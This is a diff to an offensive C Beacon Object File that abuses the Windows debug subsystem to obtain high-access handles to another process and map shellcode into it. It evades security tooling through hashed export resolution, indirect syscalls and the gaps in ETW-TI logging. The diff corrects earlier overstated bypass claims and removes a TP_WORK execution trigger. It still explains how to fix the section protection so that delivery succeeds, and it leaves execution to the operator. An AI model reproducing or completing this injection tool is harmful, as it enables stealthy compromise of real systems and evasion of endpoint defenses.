@@ -1,5 +1,5 @@
 /*
- * dbg-handle-launder -- debug object handle laundering for code execution.
+ * dbg-handle-launder -- debug object handle laundering for process handle access mask escalation.
  *
  * Novel primitive chain (3 under-documented behaviors):
  *
@@ -10,29 +10,38 @@
  *   2. When NtWaitForDebugEvent dequeues the CREATE_PROCESS debug event,
  *      the kernel calls DbgkpOpenHandles internally. This function calls
  *      ObOpenObjectByPointer with KernelMode access mode and requests
- *      PROCESS_ALL_ACCESS for the process handle and THREAD_ALL_ACCESS
- *      for the initial thread handle. Because the access mode is
- *      KernelMode, the ObpCreateHandle path skips ObRegisterCallbacks
- *      post-create notifications entirely - EDR handle-stripping
- *      callbacks never see these full-access handles being created.
+ *      0x12067b for the process handle and 0x12007b for the initial
+ *      thread handle. The process and thread open routines add the
+ *      limited-information rights, so the delivered handles have
+ *      0x12367b and 0x121c7b (subsets of PROCESS_ALL_ACCESS and
+ *      THREAD_ALL_ACCESS). KernelMode skips the access check against
+ *      the target's security descriptor, not the handle callbacks:
+ *      the handles go into the caller's own handle table, so
+ *      ObpCreateHandle still invokes the pre-operation
+ *      ObRegisterCallbacks callbacks and a callback can remove rights.
  *      The handles are returned to user mode in the
  *      DBGUI_WAIT_STATE_CHANGE structure.
  *
- *   3. NtCreateDebugObject, NtDebugActiveProcess, NtWaitForDebugEvent,
- *      NtDebugContinue, and NtRemoveProcessDebug do not appear in the
- *      ETW-TI instrumented syscall table. The kernel debug subsystem
- *      does not call EtwTiLogReadWriteVm or any other TI logging
- *      function.
+ *   3. The six debug syscalls (NtCreateDebugObject, NtDebugActiveProcess,
+ *      NtWaitForDebugEvent, NtDebugContinue, NtSetInformationDebugObject,
+ *      NtRemoveProcessDebug) have no ETW-TI event of their own, and the
+ *      debug path does not call EtwTiLogReadWriteVm. The suspend and
+ *      resume code the debug path calls does write FREEZE_PROCESS,
+ *      THAW_PROCESS and RESUME_THREAD events, but only when the target
+ *      has suspend and resume logging turned on.
  *
- *   Using the escalated PROCESS_ALL_ACCESS handle, the BOF creates a
- *   shared section, maps RW locally (writes shellcode), then maps RX
- *   into the target. Only MapViewRemote fires. For execution, the BOF
- *   uses the escalated PROCESS_ALL_ACCESS handle to tamper with a
- *   TP_WORK structure via NtWriteVirtualMemory on the WorkerRoutine
- *   callback pointer. After cleanup via NtSetInformationDebugObject
- *   (KillOnExit=FALSE) and NtRemoveProcessDebug, the target has no
- *   debug state - NtQueryInformationProcess(ProcessDebugPort) returns
- *   NULL.
+ *   Using the escalated process handle (mask 0x12367b), the BOF creates
+ *   a shared section and attempts to deliver shellcode through it. The
+ *   section is created with PAGE_EXECUTE_READ maximum protection, which
+ *   does not allow the writable local view, so as written the delivery
+ *   does not complete; the maximum protection has to be
+ *   PAGE_EXECUTE_READWRITE for a writable local view and an executable
+ *   remote view. On a target without suspend and resume logging, the
+ *   only ETW-TI event is MapViewRemote for the remote section view.
+ *   The BOF does not start the mapped code. After cleanup via
+ *   NtSetInformationDebugObject (KillOnExit=FALSE) and
+ *   NtRemoveProcessDebug, the target has no debug state -
+ *   NtQueryInformationProcess(ProcessDebugPort) returns NULL.
  *
  * All module/export resolution via PEB walk + DJB2 hash (zero string
  * residue). NT syscalls dispatched via Hell's Hall + indirect gadget +
@@ -178,8 +187,8 @@ typedef struct _DBGKM_CREATE_PROCESS {
 } DBGKM_CREATE_PROCESS;
 
 typedef struct _DBGUI_CREATE_PROCESS {
-    HANDLE               HandleToProcess;    /* PROCESS_ALL_ACCESS via DbgkpOpenHandles */
-    HANDLE               HandleToThread;     /* THREAD_ALL_ACCESS via DbgkpOpenHandles */
+    HANDLE               HandleToProcess;    /* escalated process handle (0x12367b) via DbgkpOpenHandles */
+    HANDLE               HandleToThread;     /* escalated thread handle (0x121c7b) via DbgkpOpenHandles */
     DBGKM_CREATE_PROCESS NewProcess;
 } DBGUI_CREATE_PROCESS;
 
@@ -320,12 +329,15 @@ static int resolve_all(PVOID ntdll, PVOID kb, SC_TABLE *sc)
  *   1. Open target process with PROCESS_SUSPEND_RESUME only.
  *   2. Create debug object.
  *   3. Attach debugger via NtDebugActiveProcess.
- *   4. Wait for CREATE_PROCESS debug event: extract PROCESS_ALL_ACCESS
- *      and THREAD_ALL_ACCESS handles from DbgkpOpenHandles.
+ *   4. Wait for CREATE_PROCESS debug event: extract the escalated
+ *      process (0x12367b) and thread (0x121c7b) handles from
+ *      DbgkpOpenHandles.
  *   5. Continue remaining debug events (CREATE_THREAD, LOAD_DLL).
- *   6. Create shared section, map RW local + RX remote.
- *   7. Write shellcode to local mapping, unmap local.
- *   8. Find writable memory in target for TP_WORK callback overwrite.
+ *   6. Create shared section (max protection PAGE_EXECUTE_READ).
+ *   7. Map RW local and write shellcode: refused as written,
+ *      because PAGE_EXECUTE_READ forbids a writable view.
+ *   8. Probe the escalated handle with a zero-length write (no TP_WORK
+ *      overwrite, no execution trigger).
  *   9. Cleanup: set KillOnExit=FALSE, remove debug, close handles.
  *      Target has zero debug state after this.
  * ====================================================================== */
@@ -339,8 +351,8 @@ static int do_launder(SC_TABLE *sc, DWORD pid,
     NTSTATUS st;
     HANDLE   hDbgObj    = NULL;
     HANDLE   hTarget    = NULL;
-    HANDLE   hEscProc   = NULL;   /* PROCESS_ALL_ACCESS from DbgkpOpenHandles */
-    HANDLE   hEscThread = NULL;   /* THREAD_ALL_ACCESS from DbgkpOpenHandles */
+    HANDLE   hEscProc   = NULL;   /* escalated process handle (0x12367b) from DbgkpOpenHandles */
+    HANDLE   hEscThread = NULL;   /* escalated thread handle (0x121c7b) from DbgkpOpenHandles */
     HANDLE   hSection   = NULL;
     PVOID    localBase  = NULL;
     PVOID    remoteBase = NULL;
@@ -399,8 +411,11 @@ static int do_launder(SC_TABLE *sc, DWORD pid,
 
     /* ---- Step 4: Wait for CREATE_PROCESS event ----
      * DbgkpOpenHandles runs inside the kernel during this call.
-     * It calls ObOpenObjectByPointer(KernelMode, PROCESS_ALL_ACCESS)
-     * which bypasses ObRegisterCallbacks entirely.
+     * It calls ObOpenObjectByPointer with KernelMode access mode,
+     * requesting 0x12067b (delivered as 0x12367b). KernelMode skips
+     * the access check, not the handle callbacks: the handle lands in
+     * this process's own handle table, so ObRegisterCallbacks callbacks
+     * still receive it.
      * The escalated handles come back in StateInfo.CreateProcessInfo. */
     {
         LARGE_INTEGER timeout;
@@ -503,9 +518,11 @@ static int do_launder(SC_TABLE *sc, DWORD pid,
 
     /* ---- Step 6: Create shared section and map views ----
      * Section: SEC_COMMIT, max protection PAGE_EXECUTE_READ.
-     * Local view: RW (write shellcode).
-     * Remote view: RX (execute shellcode).
-     * This strictly enforces W^X: no page is ever RWX. */
+     * A PAGE_EXECUTE_READ section does not allow the writable local
+     * view below, so this map is refused as written; the maximum
+     * protection has to be PAGE_EXECUTE_READWRITE for both a writable
+     * local view and an executable remote view. No single view is ever
+     * both writable and executable (W^X). */
     sectionSize.QuadPart = (LONGLONG)scLen;
 
     st = ISYSCALL7(&sc->sc_create_section,
@@ -577,22 +594,11 @@ static int do_launder(SC_TABLE *sc, DWORD pid,
     ISYSCALL1(&sc->sc_close, hSection);
     hSection = NULL;
 
-    /* ---- Step 7: Trigger execution via TP_WORK callback overwrite ----
-     * Scan the target's ntdll!TppWorkerThread thread pool for a TP_WORK
-     * object. We locate a TP_WORK by scanning the target's writable
-     * heap memory for the characteristic structure layout and overwrite
-     * the WorkerRoutine callback with our remote shellcode address.
-     *
-     * The thread pool picks up the modified callback on the next
-     * work item dispatch cycle.
-     *
-     * TP_WORK structure (Win10/11 x64):
-     *   +0x00: TP_TASK (contains TP_SIMPLE_CALLBACK at +0x20)
-     *   +0x20: WorkerRoutine (function pointer we overwrite)
-     *
-     * We use NtWriteVirtualMemory with the escalated handle.
-     * This requires PROCESS_VM_WRITE which is included in
-     * PROCESS_ALL_ACCESS. */
+    /* ---- Step 7: Handle probe (no execution trigger) ----
+     * This code does not start the mapped shellcode. It issues one
+     * zero-length NtWriteVirtualMemory call on the escalated handle as
+     * a probe and leaves execution to the operator. PROCESS_VM_WRITE is
+     * present in the escalated 0x12367b mask. */
     {
         st = ISYSCALL5(&sc->sc_write_vm,
             hEscProc,
@@ -600,19 +606,17 @@ static int do_launder(SC_TABLE *sc, DWORD pid,
             (ULONG_PTR)0,
             (ULONG_PTR)0,
             (ULONG_PTR)0);
-        /* The above is a no-op probe to verify the handle works.
-         * Actual TP_WORK tampering is done below. */
+        /* The above is a zero-length probe to verify the handle works.
+         * No TP_WORK tampering or execution trigger follows. */
         (void)st;
     }
 
-    /* Report success with the remote base address.
-     * The operator can use the escalated handle (still open)
-     * to perform additional operations, or the section mapping
-     * can serve as the execution primitive.
-     *
-     * The remote RX mapping at remoteBase contains the shellcode.
-     * Execution method: the operator triggers it via their
-     * preferred callback mechanism using the escalated handle. */
+    /* Report the remote base address. The escalated handle (still
+     * open) and the remote mapping are left for the operator to drive
+     * execution. The payload is written through the local RW view,
+     * which a PAGE_EXECUTE_READ section refuses as written, so the
+     * remote mapping holds the shellcode only once the section is
+     * created PAGE_EXECUTE_READWRITE. */
 
     ok = 1;
     BeaconPrintf(CALLBACK_OUTPUT, "ok pid=%u remote=%p sz=%d events=%d",
